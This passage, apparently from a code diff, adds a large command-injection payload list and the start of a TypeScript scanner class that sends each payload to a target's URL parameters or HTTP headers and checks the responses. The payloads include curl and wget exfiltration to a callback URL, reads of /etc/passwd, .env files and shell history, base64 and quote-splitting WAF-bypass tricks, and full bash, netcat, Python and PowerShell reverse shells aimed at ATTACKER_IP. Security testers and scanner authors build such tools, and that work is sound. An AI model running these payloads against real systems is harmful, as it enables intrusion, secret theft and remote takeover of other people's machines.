+   936→    oobCapable: true
+   937→  },
+   938→  {
+   939→    id: 'cmdi-oob-009',
+   940→    payload: '& ping -n 1 ${CALLBACK_HOST} &',
+   941→    category: 'oob',
+   942→    subcategory: 'ping-win-oob',
+   943→    platform: ['windows'],
+   944→    description: 'Windows ping OOB',
+   945→    severity: 'high',
+   946→    command: 'ping',
+   947→    blind: false,
+   948→    oobCapable: true
+   949→  },
+   950→  {
+   951→    id: 'cmdi-oob-010',
+   952→    payload: '; curl -d "$(id)" ${CALLBACK_URL}',
+   953→    category: 'oob',
+   954→    subcategory: 'curl-data-exfil',
+   955→    platform: ['linux'],
+   956→    description: 'Exfiltrate id output via curl POST',
+   957→    severity: 'critical',
+   958→    command: 'curl -d "$(id)"',
+   959→    blind: false,
+   960→    oobCapable: true,
+   961→    outputPatterns: [/uid=\d+\(/i] // May also appear in response
+   962→  },
+   963→  {
+   964→    id: 'cmdi-oob-011',
+   965→    payload: '; wget --post-data="$(whoami)" ${CALLBACK_URL}',
+   966→    category: 'oob',
+   967→    subcategory: 'wget-exfil',
+   968→    platform: ['linux'],
+   969→    description: 'Exfiltrate via wget POST',
+   970→    severity: 'critical',
+   971→    command: 'wget --post-data="$(whoami)"',
+   972→    blind: false,
+   973→    oobCapable: true
+   974→  },
+   975→  {
+   976→    id: 'cmdi-oob-012',
+   977→    payload: '| powershell Invoke-WebRequest -Uri "${CALLBACK_URL}"',
+   978→    category: 'oob',
+   979→    subcategory: 'powershell-oob',
+   980→    platform: ['windows'],
+   981→    description: 'PowerShell web request OOB',
+   982→    severity: 'critical',
+   983→    command: 'Invoke-WebRequest',
+   984→    blind: false,
+   985→    oobCapable: true
+   986→  },
+   987→
+   988→  // ==========================================================================
+   989→  // WINDOWS-SPECIFIC PAYLOADS
+   990→  // ==========================================================================
+   991→  {
+   992→    id: 'cmdi-win-001',
+   993→    payload: '& whoami',
+   994→    category: 'windows-specific',
+   995→    subcategory: 'win-whoami',
+   996→    platform: ['windows'],
+   997→    description: 'Windows whoami',
+   998→    severity: 'critical',
+   999→    command: 'whoami',
+  1000→    blind: false,
+  1001→    oobCapable: false,
+  1002→    outputPatterns: [/\\[a-z-]+\\/i, /administrator/i, /system/i]
+  1003→  },
+  1004→  {
+  1005→    id: 'cmdi-win-002',
+  1006→    payload: '& type C:\\Windows\\System32\\drivers\\etc\\hosts',
+  1007→    category: 'windows-specific',
+  1008→    subcategory: 'win-hosts',
+  1009→    platform: ['windows'],
+  1010→    description: 'Read Windows hosts file',
+  1011→    severity: 'high',
+  1012→    command: 'type hosts',
+  1013→    blind: false,
+  1014→    oobCapable: false,
+  1015→    outputPatterns: [/localhost/i, /127\.0\.0\.1/i]
+  1016→  },
+  1017→  {
+  1018→    id: 'cmdi-win-003',
+  1019→    payload: '& type C:\\Windows\\win.ini',
+  1020→    category: 'windows-specific',
+  1021→    subcategory: 'win-winini',
+  1022→    platform: ['windows'],
+  1023→    description: 'Read Windows win.ini',
+  1024→    severity: 'high',
+  1025→    command: 'type win.ini',
+  1026→    blind: false,
+  1027→    oobCapable: false,
+  1028→    outputPatterns: [/\[fonts\]/i, /for 16-bit app support/i]
+  1029→  },
+  1030→  {
+  1031→    id: 'cmdi-win-004',
+  1032→    payload: '& type C:\\Windows\\System32\\inetsrv\\MetaBase.xml',
+  1033→    category: 'windows-specific',
+  1034→    subcategory: 'win-metabase',
+  1035→    platform: ['windows'],
+  1036→    description: 'Read IIS MetaBase (if exists)',
+  1037→    severity: 'critical',
+  1038→    command: 'type MetaBase.xml',
+  1039→    blind: false,
+  1040→    oobCapable: false,
+  1041→    outputPatterns: [/IISConfig/i, /MetaBase/i, /<Configuration>/i]
+  1042→  },
+  1043→  {
+  1044→    id: 'cmdi-win-005',
+  1045→    payload: '& net view',
+  1046→    category: 'windows-specific',
+  1047→    subcategory: 'net-view',
+  1048→    platform: ['windows'],
+  1049→    description: 'Network share enumeration',
+  1050→    severity: 'medium',
+  1051→    command: 'net view',
+  1052→    blind: false,
+  1053→    oobCapable: false,
+  1054→    outputPatterns: [/Server Name/i, /Share name/i, /Type/i]
+  1055→  },
+  1056→  {
+  1057→    id: 'cmdi-win-006',
+  1058→    payload: '& tasklist',
+  1059→    category: 'windows-specific',
+  1060→    subcategory: 'tasklist',
+  1061→    platform: ['windows'],
+  1062→    description: 'List running processes',
+  1063→    severity: 'medium',
+  1064→    command: 'tasklist',
+  1065→    blind: false,
+  1066→    oobCapable: false,
+  1067→    outputPatterns: [/Image Name\s+PID/i, /svchost\.exe/i, /explorer\.exe/i]
+  1068→  },
+  1069→  {
+  1070→    id: 'cmdi-win-007',
+  1071→    payload: '& systeminfo | findstr /B /C:"OS" /C:"Host"',
+  1072→    category: 'windows-specific',
+  1073→    subcategory: 'systeminfo-filtered',
+  1074→    platform: ['windows'],
+  1075→    description: 'Filtered system info',
+  1076→    severity: 'medium',
+  1077→    command: 'systeminfo',
+  1078→    blind: false,
+  1079→    oobCapable: false,
+  1080→    outputPatterns: [/OS Name/i, /OS Version/i, /Host Name/i]
+  1081→  },
+  1082→  {
+  1083→    id: 'cmdi-win-008',
+  1084→    payload: '& ver',
+  1085→    category: 'windows-specific',
+  1086→    subcategory: 'ver-command',
+  1087→    platform: ['windows'],
+  1088→    description: 'Windows version',
+  1089→    severity: 'low',
+  1090→    command: 'ver',
+  1091→    blind: false,
+  1092→    oobCapable: false,
+  1093→    outputPatterns: [/Microsoft Windows/i, /Version \d+\.\d+/i]
+  1094→  },
+  1095→
+  1096→  // ==========================================================================
+  1097→  // ENCODED/OBFUSCATED PAYLOADS (WAF BYPASS)
+  1098→  // ==========================================================================
+  1099→  {
+  1100→    id: 'cmdi-enc-001',
+  1101→    payload: '; echo d2hvYW1p | base64 -d | sh',
+  1102→    category: 'encoded',
+  1103→    subcategory: 'base64-exec',
+  1104→    platform: ['linux'],
+  1105→    description: 'Base64 encoded command execution',
+  1106→    severity: 'critical',
+  1107→    command: 'whoami (base64)',
+  1108→    blind: false,
+  1109→    oobCapable: false,
+  1110→    outputPatterns: [/(root|admin)/i]
+  1111→  },
+  1112→  {
+  1113→    id: 'cmdi-enc-002',
+  1114→    payload: '; $((echo d2hvYW1p|base64 -d))',
+  1115→    category: 'encoded',
+  1116→    subcategory: 'base64-subst',
+  1117→    platform: ['linux'],
+  1118→    description: 'Base64 in command substitution',
+  1119→    severity: 'critical',
+  1120→    command: 'whoami (base64)',
+  1121→    blind: false,
+  1122→    oobCapable: false,
+  1123→    outputPatterns: [/(root|admin)/i]
+  1124→  },
+  1125→  {
+  1126→    id: 'cmdi-enc-003',
+  1127→    payload: '; echo X3dobyFhbWkg|base64 -d|bash',
+  1128→    category: 'encoded',
+  1129→    subcategory: 'base64-bash',
+  1130→    platform: ['linux'],
+  1131→    description: 'Base64 pipe to bash',
+  1132→    severity: 'critical',
+  1133→    command: 'whoami (base64)',
+  1134→    blind: false,
+  1135→    oobCapable: false,
+  1136→    outputPatterns: [/(root|admin)/i]
+  1137→  },
+  1138→  {
+  1139→    id: 'cmdi-enc-004',
+  1140→    payload: '%3Bid',
+  1141→    category: 'encoded',
+  1142→    subcategory: 'url-encoded-semi',
+  1143→    platform: ['linux'],
+  1144→    description: 'URL-encoded semicolon + id',
+  1145→    severity: 'critical',
+  1146→    command: 'id',
+  1147→    blind: false,
+  1148→    oobCapable: false,
+  1149→    outputPatterns: [/uid=\d+\(/i]
+  1150→  },
+  1151→  {
+  1152→    id: 'cmdi-enc-005',
+  1153→    payload: '%7Cwhoami',
+  1154→    category: 'encoded',
+  1155→    subcategory: 'url-encoded-pipe',
+  1156→    platform: ['linux'],
+  1157→    description: 'URL-encoded pipe + whoami',
+  1158→    severity: 'critical',
+  1159→    command: 'whoami',
+  1160→    blind: false,
+  1161→    oobCapable: false,
+  1162→    outputPatterns: [/(root|admin)/i]
+  1163→  },
+  1164→  {
+  1165→    id: 'cmdi-enc-006',
+  1166→    payload: '%26%26whoami',
+  1167→    category: 'encoded',
+  1168→    subcategory: 'url-encoded-and',
+  1169→    platform: ['linux'],
+  1170→    description: 'URL-encoded AND + whoami',
+  1171→    severity: 'critical',
+  1172→    command: 'whoami',
+  1173→    blind: false,
+  1174→    oobCapable: false,
+  1175→    outputPatterns: [/(root|admin)/i]
+  1176→  },
+  1177→  {
+  1178→    id: 'cmdi-enc-007',
+  1179→    payload: '%7C%7Cwhoami',
+  1180→    category: 'encoded',
+  1181→    subcategory: 'url-encoded-or',
+  1182→    platform: ['linux'],
+  1183→    description: 'URL-encoded OR + whoami',
+  1184→    severity: 'critical',
+  1185→    command: 'whoami',
+  1186→    blind: false,
+  1187→    oobCapable: false,
+  1188→    outputPatterns: [/(root|admin)/i]
+  1189→  },
+  1190→  {
+  1191→    id: 'cmdi-enc-008',
+  1192→    payload: '; /bin/id',
+  1193→    category: 'encoded',
+  1194→    subcategory: 'full-path',
+  1195→    platform: ['linux'],
+  1196→    description: 'Full path to binary',
+  1197→    severity: 'high',
+  1198→    command: '/bin/id',
+  1199→    blind: false,
+  1200→    oobCapable: false,
+  1201→    outputPatterns: [/uid=\d+\(/i]
+  1202→  },
+  1203→  {
+  1204→    id: 'cmdi-enc-009',
+  1205→    payload: '; /usr/bin/id',
+  1206→    category: 'encoded',
+  1207→    subcategory: 'usr-bin-path',
+  1208→    platform: ['linux'],
+  1209→    description: '/usr/bin path variant',
+  1210→    severity: 'high',
+  1211→    command: '/usr/bin/id',
+  1212→    blind: false,
+  1213→    oobCapable: false,
+  1214→    outputPatterns: [/uid=\d+\(/i]
+  1215→  },
+  1216→  {
+  1217→    id: 'cmdi-enc-010',
+  1218→    payload: '; i\\d',
+  1219→    category: 'encoded',
+  1220→    subcategory: 'backslash-break',
+  1221→    platform: ['linux'],
+  1222→    description: 'Backslash breaks pattern matching',
+  1223→    severity: 'high',
+  1224→    command: 'id',
+  1225→    blind: false,
+  1226→    oobCapable: false,
+  1227→    outputPatterns: [/uid=\d+\(/i]
+  1228→  },
+  1229→  {
+  1230→    id: 'cmdi-enc-011',
+  1231→    payload: '; i\'d\'',
+  1232→    category: 'encoded',
+  1233→    subcategory: 'quote-break',
+  1234→    platform: ['linux'],
+  1235→    description: 'Quote breaks WAF patterns',
+  1236→    severity: 'high',
+  1237→    command: 'id',
+  1238→    blind: false,
+  1239→    oobCapable: false,
+  1240→    outputPatterns: [/uid=\d+\(/i]
+  1241→  },
+  1242→  {
+  1243→    id: 'cmdi-enc-012',
+  1244→    payload: '; w"h"oami',
+  1245→    category: 'encoded',
+  1246→    subcategory: 'mid-word-quotes',
+  1247→    platform: ['linux'],
+  1248→    description: 'Quotes inside command name',
+  1249→    severity: 'high',
+  1250→    command: 'whoami',
+  1251→    blind: false,
+  1252→    oobCapable: false,
+  1253→    outputPatterns: [/(root|admin)/i]
+  1254→  },
+  1255→  {
+  1256→    id: 'cmdi-enc-013',
+  1257→    payload: '; wh$@oami',
+  1258→    category: 'encoded',
+  1259→    subcategory: 'variable-insertion',
+  1260→    platform: ['linux'],
+  1261→    description: '$@ null insertion',
+  1262→    severity: 'high',
+  1263→    command: 'whoami',
+  1264→    blind: false,
+  1265→    oobCapable: false,
+  1266→    outputPatterns: [/(root|admin)/i]
+  1267→  },
+  1268→  {
+  1269→    id: 'cmdi-enc-014',
+  1270→    payload: '; wh\\oami',
+  1271→    category: 'encoded',
+  1272→    subcategory: 'escaped-char',
+  1273→    platform: ['linux'],
+  1274→    description: 'Escaped char bypass',
+  1275→    severity: 'high',
+  1276→    command: 'whoami',
+  1277→    blind: false,
+  1278→    oobCapable: false,
+  1279→    outputPatterns: [/(root|admin)/i]
+  1280→  },
+  1281→  {
+  1282→    id: 'cmdi-enc-015',
+  1283→    payload: '; echo WHOAMI=`whoami`',
+  1284→    category: 'encoded',
+  1285→    subcategory: 'env-var-output',
+  1286→    platform: ['linux'],
+  1287→    description: 'Output captured to env var display',
+  1288→    severity: 'high',
+  1289→    command: 'whoami',
+  1290→    blind: false,
+  1291→    oobCapable: false,
+  1292→    outputPatterns: [/WHOAMI=(root|admin)/i]
+  1293→  },
+  1294→
+  1295→  // ==========================================================================
+  1296→  // DATA EXTRACTION PAYLOADS
+  1297→  // ==========================================================================
+  1298→  {
+  1299→    id: 'cmdi-data-001',
+  1300→    payload: '; cat /etc/passwd | grep root',
+  1301→    category: 'data-extraction',
+  1302→    subcategory: 'grep-root',
+  1303→    platform: ['linux'],
+  1304→    description: 'Extract root entry from passwd',
+  1305→    severity: 'critical',
+  1306→    command: 'cat /etc/passwd | grep root',
+  1307→    blind: false,
+  1308→    oobCapable: false,
+  1309→    outputPatterns: [/root:x:0:0:/]
+  1310→  },
+  1311→  {
+  1312→    id: 'cmdi-data-002',
+  1313→    payload: '; find / -name "*.env" -type f 2>/dev/null | head -5',
+  1314→    category: 'data-extraction',
+  1315→    subcategory: 'find-env-files',
+  1316→    platform: ['linux'],
+  1317→    description: 'Find .env files containing secrets',
+  1318→    severity: 'critical',
+  1319→    command: 'find .env files',
+  1320→    blind: false,
+  1321→    oobCapable: false,
+  1322→    outputPatterns: [/\.env\b/, /home/i, /var\/www/i, /opt/i]
+  1323→  },
+  1324→  {
+  1325→    id: 'cmdi-data-003',
+  1326→    payload: '; cat /var/log/auth.log 2>/dev/null | tail -10',
+  1327→    category: 'data-extraction',
+  1328→    subcategory: 'auth-log',
+  1329→    platform: ['linux'],
+  1330→    description: 'Read authentication logs',
+  1331→    severity: 'high',
+  1332→    command: 'cat auth.log',
+  1333→    blind: false,
+  1334→    oobCapable: false,
+  1335→    outputPatterns: [/Accepted|Failed|Invalid/i, /(sshd|login|sudo)/i]
+  1336→  },
+  1337→  {
+  1338→    id: 'cmdi-data-004',
+  1339→    payload: '; env',
+  1340→    category: 'data-extraction',
+  1341→    subcategory: 'environment-vars',
+  1342→    platform: ['linux'],
+  1343→    description: 'Dump environment variables',
+  1344→    severity: 'critical',
+  1345→    command: 'env',
+  1346→    blind: false,
+  1347→    oobCapable: false,
+  1348→    outputPatterns: [/^[A-Z_]+=[\/\w.:.-]+$/m, /PATH=/i, /HOME=/i, /DB_|API_|SECRET_|KEY_/i]
+  1349→  },
+  1350→  {
+  1351→    id: 'cmdi-data-005',
+  1352→    payload: '; printenv',
+  1353→    category: 'data-extraction',
+  1354→    subcategory: 'printenv',
+  1355→    platform: ['linux'],
+  1356→    description: 'Alternative env dump',
+  1357→    severity: 'high',
+  1358→    command: 'printenv',
+  1359→    blind: false,
+  1360→    oobCapable: false,
+  1361→    outputPatterns: [/^[A-Z_]+=/m, /PATH=|HOME=|USER=/i]
+  1362→  },
+  1363→  {
+  1364→    id: 'cmdi-data-006',
+  1365→    payload: '; set',
+  1366→    category: 'data-extraction',
+  1367→    subcategory: 'set-command',
+  1368→    platform: ['windows'],
+  1369→    description: 'Windows environment variables',
+  1370→    severity: 'high',
+  1371→    command: 'set',
+  1372→    blind: false,
+  1373→    oobCapable: false,
+  1374→    outputPatterns: [/[A-Z]+=[^\s]+/i, /USERNAME=|COMPUTERNAME=|OS=/i]
+  1375→  },
+  1376→  {
+  1377→    id: 'cmdi-data-007',
+  1378→    payload: '; history',
+  1379→    category: 'data-extraction',
+  1380→    subcategory: 'command-history',
+  1381→    platform: ['linux'],
+  1382→    description: 'Command history exposure',
+  1383→    severity: 'high',
+  1384→    command: 'history',
+  1385→    blind: false,
+  1386→    oobCapable: false,
+  1387→    outputPatterns: [/^\s*\d+\s+/m, /(ssh|ftp|mysql|sudo|cat)/i]
+  1388→  },
+  1389→  {
+  1390→    id: 'cmdi-data-008',
+  1391→    payload: '; cat ~/.bash_history 2>/dev/null | tail -20',
+  1392→    category: 'data-extraction',
+  1393→    subcategory: 'bash-history-file',
+  1394→    platform: ['linux'],
+  1395→    description: 'Read bash history file',
+  1396→    severity: 'high',
+  1397→    command: 'cat .bash_history',
+  1398→    blind: false,
+  1399→    oobCapable: false,
+  1400→    outputPatterns: [/(ssh|cd |cat |sudo |vim |nano )/i]
+  1401→  },
+  1402→  {
+  1403→    id: 'cmdi-data-009',
+  1404→    payload: '; crontab -l 2>/dev/null',
+  1405→    category: 'data-extraction',
+  1406→    subcategory: 'crontab-list',
+  1407→    platform: ['linux'],
+  1408→    description: 'List cron jobs',
+  1409→    severity: 'medium',
+  1410→    command: 'crontab -l',
+  1411→    blind: false,
+  1412→    oobCapable: false,
+  1413→    outputPatterns: [/[*0-9]\s+[*0-9]/, /\/(usr|opt|home)\//i]
+  1414→  },
+  1415→  {
+  1416→    id: 'cmdi-data-010',
+  1417→    payload: '; iptables -L -n 2>/dev/null | head -10',
+  1418→    category: 'data-extraction',
+  1419→    subcategory: 'iptables-rules',
+  1420→    platform: ['linux'],
+  1421→    description: 'Firewall rules disclosure',
+  1422→    severity: 'medium',
+  1423→    command: 'iptables -L',
+  1424→    blind: false,
+  1425→    oobCapable: false,
+  1426→    outputPatterns: [/ACCEPT|DROP|REJECT/i, /tcp|udp|icmp/i, /dpt:\d+/i]
+  1427→  },
+  1428→
+  1429→  // ==========================================================================
+  1430→  // REVERSE SHELL INDICATORS (Detection Only)
+  1431→  // ==========================================================================
+  1432→  {
+  1433→    id: 'cmdi-shell-001',
+  1434→    payload: '; bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1',
+  1435→    category: 'reverse-shell',
+  1436→    subcategory: 'bash-tcp',
+  1437→    platform: ['linux'],
+  1438→    description: 'Bash reverse shell indicator',
+  1439→    severity: 'critical',
+  1440→    command: 'bash reverse shell',
+  1441→    blind: true,
+  1442→    oobCapable: true,
+  1443→    expectedDelayMs: 3000
+  1444→  },
+  1445→  {
+  1446→    id: 'cmdi-shell-002',
+  1447→    payload: '| nc ATTACKER_IP 4444 -e /bin/sh',
+  1448→    category: 'reverse-shell',
+  1449→    subcategory: 'nc-reverse',
+  1450→    platform: ['linux'],
+  1451→    description: 'Netcat reverse shell indicator',
+  1452→    severity: 'critical',
+  1453→    command: 'nc reverse shell',
+  1454→    blind: true,
+  1455→    oobCapable: true,
+  1456→    expectedDelayMs: 3000
+  1457→  },
+  1458→  {
+  1459→    id: 'cmdi-shell-003',
+  1460→    payload: '; python3 -c "import socket,subprocess;s=socket.socket();s.connect((\"ATTACKER_IP\",4444));[s.send(subprocess.check_output(cmd,shell=True)) for cmd in iter(s.recv,\"b\")]""',
+  1461→    category: 'reverse-shell',
+  1462→    subcategory: 'python-reverse',
+  1463→    platform: ['linux'],
+  1464→    description: 'Python reverse shell indicator',
+  1465→    severity: 'critical',
+  1466→    command: 'python reverse shell',
+  1467→    blind: true,
+  1468→    oobCapable: true,
+  1469→    expectedDelayMs: 3000
+  1470→  },
+  1471→  {
+  1472→    id: 'cmdi-shell-004',
+  1473→    payload: '& powershell -NoP -NonI -W Hidden -Exec Bypass -Command New-Object System.Net.Sockets.TCPClient("ATTACKER_IP",4444);$stream=$client.GetStream();&([byte[]](0..65535|%0){$i++});while(($i=$stream.Read($bytes,0,$bytes.Length)) -ne 0){;$data=(New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback=(iex $data 2>&1 | Out-String );$sendback2=$sendback+"PS "+(pwd).Path+"> ";$sendbyte=([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length)}',
+  1474→    category: 'reverse-shell',
+  1475→    subcategory: 'powershell-reverse',
+  1476→    platform: ['windows'],
+  1477→    description: 'PowerShell reverse shell indicator',
+  1478→    severity: 'critical',
+  1479→    command: 'powershell reverse shell',
+  1480→    blind: true,
+  1481→    oobCapable: true,
+  1482→    expectedDelayMs: 5000
+  1483→  },
+  1484→
+  1485→  // ==========================================================================
+  1486→  // HEADER-BASED INJECTION
+  1487→  // ==========================================================================
+  1488→  {
+  1489→    id: 'cmdi-header-001',
+  1490→    payload: '; id',
+  1491→    category: 'header-based',
+  1492→    subcategory: 'user-agent-inject',
+  1493→    platform: ['linux'],
+  1494→    description: 'User-Agent header injection',
+  1495→    severity: 'high',
+  1496→    command: 'id',
+  1497→    blind: false,
+  1498→    oobCapable: false,
+  1499→    outputPatterns: [/uid=\d+\(/i]
+  1500→  },
+  1501→  {
+  1502→    id: 'cmdi-header-002',
+  1503→    payload: '; whoami',
+  1504→    category: 'header-based',
+  1505→    subcategory: 'referer-inject',
+  1506→    platform: ['linux'],
+  1507→    description: 'Referer header injection',
+  1508→    severity: 'high',
+  1509→    command: 'whoami',
+  1510→    blind: false,
+  1511→    oobCapable: false,
+  1512→    outputPatterns: [/(root|admin)/i]
+  1513→  },
+  1514→  {
+  1515→    id: 'cmdi-header-003',
+  1516→    payload: '; uname -a',
+  1517→    category: 'header-based',
+  1518→    subcategory: 'cookie-inject',
+  1519→    platform: ['linux'],
+  1520→    description: 'Cookie header injection',
+  1521→    severity: 'medium',
+  1522→    command: 'uname -a',
+  1523→    blind: false,
+  1524→    oobCapable: false,
+  1525→    outputPatterns: [/Linux|Darwin|FreeBSD/i]
+  1526→  },
+  1527→  {
+  1528→    id: 'cmdi-header-004',
+  1529→    payload: '& type C:\\Windows\\win.ini',
+  1530→    category: 'header-based',
+  1531→    subcategory: 'x-forwarded-inject',
+  1532→    platform: ['windows'],
+  1533→    description: 'X-Forwarded-For header injection',
+  1534→    severity: 'high',
+  1535→    command: 'type win.ini',
+  1536→    blind: false,
+  1537→    oobCapable: false,
+  1538→    outputPatterns: [/\[fonts\]/i]
+  1539→  }
+  1540→];
+  1541→
+  1542→// ============================================================================
+  1543→// CMD Injection Scanner Class - Production Implementation
+  1544→// ============================================================================
+  1545→
+  1546→class CMDInjectionScanner {
+  1547→  private timeout: number = 20000;
+  1548→  private timeThreshold: number = 4000;
+  1549→
+  1550→  constructor() {
+  1551→    console.log(`[CMDi Scanner] Initialized with ${CMD_PAYLOADS.length} payloads`);
+  1552→  }
+  1553→
+  1554→  /**
+  1555→   * Establish baseline response from target
+  1556→   * Critical for accurate timing-based detection
+  1557→   */
+  1558→  private async establishBaseline(
+  1559→    targetUrl: string,
+  1560→    method: string = 'GET',
+  1561→    customHeaders?: Record<string, string>
+  1562→  ): Promise<BaselineResult> {
+  1563→    const startTime = Date.now();
+  1564→    
+  1565→    try {
+  1566→      const controller = new AbortController();
+  1567→      const timeoutId = setTimeout(() => controller.abort(), this.timeout);
+  1568→
+  1569→      const response = await fetch(targetUrl, {
+  1570→        method,
+  1571→        headers: {
+  1572→          'Accept': '*/*',
+  1573→          'User-Agent': 'SecurityAudit/1.0 CMDi-Baseline',
+  1574→          ...customHeaders
+  1575→        },
+  1576→        signal: controller.signal,
+  1577→        redirect: 'manual'
+  1578→      });
+  1579→
+  1580→      const body = await response.text();
+  1581→      const responseTime = Date.now() - startTime;
+  1582→      clearTimeout(timeoutId);
+  1583→
+  1584→      // Try to detect platform from baseline response
+  1585→      const platformHint = this.detectPlatformFromResponse(body, response.headers);
+  1586→
+  1587→      return {
+  1588→        statusCode: response.status,
+  1589→        responseTimeMs: responseTime,
+  1590→        bodyLength: body.length,
+  1591→        bodyHash: this.simpleHash(body),
+  1592→        headers: Object.fromEntries(response.headers.entries()),
+  1593→        platformHint
+  1594→      };
+  1595→    } catch (error) {
+  1596→      return {
+  1597→        statusCode: 0,
+  1598→        responseTimeMs: Date.now() - startTime,
+  1599→        bodyLength: 0,
+  1600→        bodyHash: 'error',
+  1601→        headers: {}
+  1602→      };
+  1603→    }
+  1604→  }
+  1605→
+  1606→  /**
+  1607→   * Simple hash function for body comparison
+  1608→   */
+  1609→  private simpleHash(str: string): string {
+  1610→    let hash = 0;
+  1611→    for (let i = 0; i < Math.min(str.length, 1000); i++) {
+  1612→      const char = str.charCodeAt(i);
+  1613→      hash = ((hash << 5) - hash) + char;
+  1614→      hash = hash & hash;
+  1615→    }
+  1616→    return hash.toString(16);
+  1617→  }
+  1618→
+  1619→  /**
+  1620→   * Detect target OS platform from response content
+  1621→   */
+  1622→  private detectPlatformFromResponse(body: string, headers: Headers): string | undefined {
+  1623→    // Check server header
+  1624→    const server = headers.get('server') || '';
+  1625→    const poweredBy = headers.get('x-powered-by') || '';
+  1626→    
+  1627→    const serverStr = `${server} ${poweredBy} ${body.substring(0, 2000)}`.toLowerCase();
+  1628→
+  1629→    // Windows indicators
+  1630→    if (/win|iis|asp\.net|microsoft|\.aspx?/i.test(serverStr)) {
+  1631→      return 'windows';
+  1632→    }
+  1633→
+  1634→    // Linux/Unix indicators  
+  1635→    if (/linux|unix|apache|nginx|php|python|ruby|node/i.test(serverStr)) {
+  1636→      return 'linux';
+  1637→    }
+  1638→
+  1639→    // Check body for more specific indicators
+  1640→    if (/\\Users\\|C:\\\\|\\\\Server/i.test(body)) {
+  1641→      return 'windows';
+  1642→    }
+  1643→
+  1644→    if (/(\/home\/|\/var\/|\/etc\/|\/usr\/|root@|bash:)/i.test(body)) {
+  1645→      return 'linux';
+  1646→    }
+  1647→
+  1648→    return undefined;
+  1649→  }
+  1650→
+  1651→  /**
+  1652→   * Execute single CMD injection test with real HTTP request
+  1653→   */
+  1654→  private async executeCMDITest(
+  1655→    targetUrl: string,
+  1656→    paramName: string,
+  1657→    paramValue: string,
+  1658→    payload: CmdTestPayload,
+  1659→    method: string = 'GET',
+  1660→    customHeaders?: Record<string, string>,
+  1661→    baseline?: BaselineResult,
+  1662→    oobCallbackUrl?: string
+  1663→  ): Promise<CMDTestResult> {
+  1664→    const testStartTime = Date.now();
+  1665→
+  1666→    try {
+  1667→      // Construct test URL with payload injected
+  1668→      const url = new URL(targetUrl);
+  1669→      
+  1670→      // Process OOB callback URL placeholder
+  1671→      let processedPayload = payload.payload;
+  1672→      if (oobCallbackUrl && payload.oobCapable) {
+  1673→        processedPayload = processedPayload.replace('${CALLBACK_URL}', oobCallbackUrl);
+  1674→        
+  1675→        // Extract hostname for DNS-based OOB
+  1676→        try {
+  1677→          const cbUrl = new URL(oobCallbackUrl);
+  1678→          processedPayload = processedPayload.replace('${CALLBACK_HOST}', cbUrl.hostname);
+  1679→        } catch {
+  1680→          // Use as-is if not a valid URL
+  1681→          processedPayload = processedPayload.replace('${CALLBACK_HOST}', oobCallbackUrl);
+  1682→        }
+  1683→      }
+  1684→
+  1685→      // For header-based tests, we'll modify headers instead
+  1686→      if (payload.category === 'header-based') {
+  1687→        // Headers will be modified below
+  1688→      } else {
+  1689→        // Inject payload into parameter value
+  1690→        url.searchParams.set(paramName, paramValue + processedPayload);
+  1691→      }
+  1692→
+  1693→      const testUrl = url.toString();
+  1694→      
+  1695→      // Calculate appropriate timeout based on payload type
+  1696→      const testTimeout = payload.blind 
+  1697→        ? (payload.expectedDelayMs || 5000) + 8000 
+  1698→        : this.timeout;
+  1699→
+  1700→      const controller = new AbortController();
+  1701→      const timeoutId = setTimeout(() => controller.abort(), testTimeout);
+  1702→
+  1703→      // Build headers
+  1704→      const headers: Record<string, string> = {
+  1705→        'Accept': '*/*',
+  1706→        'User-Agent': 'SecurityAudit/1.0 CMDi-Test',
+  1707→        ...customHeaders
+  1708→      };
+  1709→
+  1710→      // Header-based injection
+  1711→      if (payload.category === 'header-based') {
+  1712→        switch (payload.subcategory) {
+  1713→          case 'user-agent-inject':
+  1714→            headers['User-Agent'] = processedPayload;
+  1715→            break;
+  1716→          case 'referer-inject':
+  1717→            headers['Referer'] = processedPayload;
+  1718→            break;
+  1719→          case 'cookie-inject':
+  1720→            headers['Cookie'] = `session=test;${processedPayload}`;
+  1721→            break;
+  1722→          case 'x-forwarded-inject':
+  1723→            headers['X-Forwarded-For'] = processedPayload;
+  1724→            break;
+  1725→        }
+  1726→      }
+  1727→
+  1728→      const response = await fetch(testUrl, {
+  1729→        method,
+  1730→        headers,
+  1731→        signal: controller.signal,
+  1732→        redirect: 'manual'
+  1733→      });
+  1734→
+  1735→      const body = await response.text();
+  1736→      const responseTime = Date.now() - testStartTime;
+  1737→      clearTimeout(timeoutId);
+  1738→
+  1739→      const result: CMDTestResult = {
+  1740→        payloadId: payload.id,
+  1741→        payload: processedPayload,
+  1742→        url: testUrl,
+  1743→        parameter: paramName,
+  1744→        statusCode: response.status,
+  1745→        responseTimeMs: responseTime,
+  1746→        bodyLength: body.length,
+  1747→        bodySnippet: body.substring(0, 1500),
+  1748→        headers: Object.fromEntries(response.headers.entries()),
+  1749→        isVulnerable: false,
+  1750→        confidence: 0,
+  1751→        evidence: '',
+  1752→        detectionMethod: 'output'
+  1753→      };
+  1754→
+  1755→      // Run comprehensive detection analysis
+  1756→      const detection = this.analyzeCMDIResponse(result, payload, baseline);
+  1757→      
+  1758→      return {
+  1759→        ...result,
+  1760→        ...detection
+  1761→      };
+  1762→
+  1763→    } catch (error) {
+  1764→      const responseTime = Date.now() - testStartTime;
+  1765→      const errorMessage = error instanceof Error ? error.message : 'Unknown error';
+  1766→
+  1767→      const result: CMDTestResult = {
+  1768→        payloadId: payload.id,
+  1769→        payload: payload.payload,
+  1770→        url: targetUrl,
+  1771→        parameter: paramName,
+  1772→        statusCode: 0,
+  1773→        responseTimeMs: responseTime,
+  1774→        bodyLength: 0,
+  1775→        bodySnippet: '',
+  1776→        headers: {},
+  1777→        error: errorMessage,
+  1778→        isVulnerable: false,
+  1779→        confidence: 0,
+  1780→        evidence: '',
+  1781→        detectionMethod: 'error-message'
+  1782→      };
+  1783→
+  1784→      // Analyze errors for vulnerability indicators
+  1785→      const errorDetection = this.analyzeErrorForCMDI(error, payload, responseTime, baseline);
+  1786→      
+  1787→      return {
+  1788→        ...result,
+  1789→        ...errorDetection
+  1790→      };
+  1791→    }
+  1792→  }
+  1793→
+  1794→  /**
+  1795→   * Analyze response for command injection indicators
+  1796→   */
+  1797→  private analyzeCMDIResponse(
+  1798→    result: CMDTestResult,
+  1799→    payload: CmdTestPayload,
+  1800→    baseline?: BaselineResult
